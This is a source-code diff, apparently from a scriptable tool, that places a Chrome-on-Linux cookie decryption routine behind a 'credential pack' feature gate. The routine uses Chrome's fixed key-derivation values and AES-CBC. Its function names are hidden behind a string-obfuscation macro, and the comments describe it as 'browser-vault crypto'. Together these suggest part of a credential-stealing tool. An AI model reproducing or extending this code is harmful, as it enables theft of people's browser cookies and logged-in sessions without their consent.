@@ -202,7 +202,7 @@ pub fn register_crypto_ext(engine: &mut rhai::Engine) {
     use cbc::cipher::{block_padding::Pkcs7, BlockDecryptMut, KeyIvInit};
 
     // PBKDF2-HMAC key derivation.
-    // hash_algo: "sha1" | "sha256"   (sha1 needed for Chrome Linux)
+    // hash_algo: "sha1" | "sha256" (sha1 needed for Chrome Linux)
     // Returns hex-encoded derived key.
     engine.register_fn(&aes_str!("internal_pbkdf2"), |password: &str, salt_hex: &str, iterations: i64, hash_algo: &str, key_len: i64| -> String {
         let salt = match hex::decode(salt_hex) {
@@ -261,6 +261,23 @@ pub fn register_crypto_ext(engine: &mut rhai::Engine) {
     // Convenience: decrypt a Chrome Linux encrypted cookie value.
     // Chrome uses: PBKDF2-SHA1("peanuts", "saltysalt", 1, 16) -> AES-128-CBC
     // with IV = b"\x20" * 16, and the ciphertext starts at byte 3 (after "v10" prefix).
+    // ── dep-cred-native gate (skeleton): browser-vault crypto rides the
+    // credpack group; OFF registers a DEP_MISSING stub instead. Mask-driven
+    // at runtime so dep activation flips it .
+    register_cred_group(engine);
+}
+
+/// Register the cred-group crypto natives (Chrome linux cookie decrypt):
+/// the real impl when the group is active (compiled-in feature or the
+/// credpack dep installed), otherwise a DEP_MISSING stub.
+pub fn register_cred_group(engine: &mut Engine) {
+    // the real impl is compiled only with dep-cred-native.
+    #[cfg(feature = "dep-cred-native")]
+    if super::depstub::group_active(super::depstub::GROUP_CRED) {
+    use pbkdf2::pbkdf2_hmac;
+    use sha1::Sha1;
+    use aes::Aes128;
+    use cbc::cipher::{block_padding::Pkcs7, BlockDecryptMut, KeyIvInit};
     engine.register_fn(&aes_str!("internal_chrome_decrypt_linux"), |encrypted_hex: &str| -> String {
         let mut data = match hex::decode(encrypted_hex) {
             Ok(d) => d,
@@ -280,4 +297,8 @@ pub fn register_crypto_ext(engine: &mut rhai::Engine) {
             Err(e) => format!("{}{:?}", aes_str!("Error: "), e),
         }
     });
+    return;
+    }
+    super::depstub::register_dep_stub(engine, super::depstub::DEP_CREDPACK, &aes_str!("internal_chrome_decrypt_linux"));
+    // ── end dep-cred-native gate ──
 }
